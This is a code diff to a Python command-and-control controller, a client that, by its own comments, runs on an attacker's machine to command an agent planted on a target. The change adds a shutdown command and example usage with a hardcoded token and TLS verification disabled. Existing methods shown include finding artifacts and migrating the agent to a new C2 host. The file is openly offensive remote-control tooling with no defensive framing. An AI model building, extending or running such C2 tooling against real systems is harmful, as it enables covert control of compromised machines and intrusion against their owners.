@@ -1,6 +1,6 @@
 import requests
 import json
-
+import time
 class C2Controller:
     """
     A controller for interacting with the C2 agent.
@@ -41,6 +41,9 @@ class C2Controller:
         """Commands the agent to find artifacts."""
         return self._send_command('/commands/find_artifacts')
 
+    def shutdown(self):
+        """Commands the agent to shut down."""
+        return self._send_command('/c2/shutdown')
     def migrate_c2(self, new_host, new_port):
         """Commands the agent to migrate to a new C2 address."""
         return self._send_command('/c2/migrate', {'host': new_host, 'port': new_port})
@@ -49,6 +52,11 @@ if __name__ == '__main__':
     # Example usage:
     # This would be run from the attacker's machine to control the agent.
     # The agent would need to be running on the target machine.
+    controller = C2Controller('https://127.0.0.1:8888', 'super-secret-dynamic-token', verify=False)
+
+    # print("[*] Shutting down agent...")
+    # shutdown_status = controller.shutdown()
+    # print(json.dumps(shutdown_status, indent=4))
     # For a self-signed cert, you would use verify=False or provide a path to the cert.
     controller = C2Controller('https://127.0.0.1:8888', 'super-secret-dynamic-token', verify=False)
 
